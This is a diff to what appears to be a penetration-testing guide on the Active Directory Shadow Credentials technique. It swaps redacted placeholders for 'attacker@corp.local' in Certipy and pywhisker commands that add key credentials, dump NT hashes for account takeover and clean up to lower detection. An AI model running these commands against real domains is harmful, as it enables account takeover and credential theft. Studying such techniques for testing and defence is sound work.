@@ -99,10 +99,10 @@ python3 PKINITtools/getnthash.py -key <AS-REP-KEY-FROM-STEP-3> corp.local/victim
 Certipy's `shadow auto` performs add → PKINIT → dump hash → cleanup automatically, which is ideal for computer-account takeover.
 
 ```bash
-certipy shadow auto -u '<EMAIL-REDACTED>' -p 'Passw0rd!' \
+certipy shadow auto -u 'attacker@corp.local' -p 'Passw0rd!' \
     -dc-ip 10.0.0.100 -account 'victim'
 # For a computer account, use the sAMAccountName with trailing $
-certipy shadow auto -u '<EMAIL-REDACTED>' -p 'Passw0rd!' \
+certipy shadow auto -u 'attacker@corp.local' -p 'Passw0rd!' \
     -dc-ip 10.0.0.100 -account 'WS01$'
 ```
 
@@ -134,7 +134,7 @@ Remove the injected Key Credential to restore the object and reduce detection fo
 python3 pywhisker.py -d "corp.local" -u "attacker" -p "Passw0rd!" \
     --target "victim" --action "remove" --device-id <DEVICE-ID>
 # Certipy shadow auto cleans up automatically; otherwise:
-certipy shadow clear -u '<EMAIL-REDACTED>' -p 'Passw0rd!' \
+certipy shadow clear -u 'attacker@corp.local' -p 'Passw0rd!' \
     -dc-ip 10.0.0.100 -account 'victim'
 ```
 
